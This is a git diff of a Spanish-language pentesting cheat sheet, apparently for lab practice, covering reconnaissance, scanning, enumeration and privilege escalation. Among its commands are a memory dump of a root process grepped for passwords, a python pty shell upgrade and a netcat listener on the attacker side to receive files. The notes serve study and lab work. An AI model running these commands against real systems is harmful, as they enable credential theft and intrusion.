@@ -50,31 +50,36 @@
 
    De mi recopilación adjunto lo siguiente:
 
-1. Reconocimiento  (OSINT)
+# 1. Reconocimiento  (OSINT)
    - URL Scan <a href="https://urlscan.io">Url scan</a>
    - DNS Dumpster <a href="https://dnsdumpster.com">Dns dumpster</a>
    - <a href="https://epieos.com">Epios</a>
 
 
-2. Escaneo de red
+# 2. Escaneo de red
    -  Netdiscover: netdiscover -r 192.168.56.0/24
    -  Arp-scan: arp-scan -l
 
-3. Vulnerabilidades
-4. Enumeración
-
+# 3. Vulnerabilidades
+# 4. Enumeración
+   ## NetBios
+   - nmap -sV --script nbstat.nse 192.168.56.136
+   ## Web 
    - Gobuster: gobuster dir -r -u http://192.168.56.111 -w /usr/share/seclists/Discovery/Web-Content/common.txt -x txt,php,html
    - Dirb: dirb http://192.168.56.111/admin /usr/share/seclists/Discovery/Web-Content/common.txt  
    
 
-5. Hacking
-6. Escalado privilegios
+# 5. Hacking
+# 6. Escalado privilegios
 
    ps -ef | grep "authenticator"
    root      2027  2025  0 11:46 ?        00:00:00 authenticator
    ./dump-memory.sh 2027  
    strings *.dump | grep -i password
 
+  -  <a href="https://book.hacktricks.xyz/linux-hardening/privilege-escalation">Book hacktrick.xyz - Linux escalation</a>
+
+Cajón desastre ;)
 ***
 Comandos útiles:
  - Shell python: python3 -c 'import pty;pty.spawn("/bin/bash")'
@@ -84,6 +89,7 @@ Comandos útiles:
      Desde atacante: # nc -nlvp 9002 > reset_root
 - Ficheros con permisos de root: find / -type f -user root -perm /4000 2>/dev/null
 https://0xdf.gitlab.io/2022/05/31/setuid-rabbithole.html#testing-on-jail
+Recursos Linux Privilege Escalation <a href="https://book.hacktricks.xyz/linux-hardening/privilege-escalation">Linux escalation</a>
 
 ***
 Working on:
@@ -97,10 +103,8 @@ Laboratorios malware y tráfico de red <a href="https://lab.dynamite.ai/">Lab Dy
 
 Interesante web con recursos para pentesting 
 <a href="https://books.spartan-cybersec.com/cppj">Spartan cybersec</a>
-
 https://book.hacktricks.xyz/linux-hardening/useful-linux-commands
 
-Recursos Linux Privilege Escalation <a href="https://book.hacktricks.xyz/linux-hardening/privilege-escalation">Linux escalation</a>
 
 
   
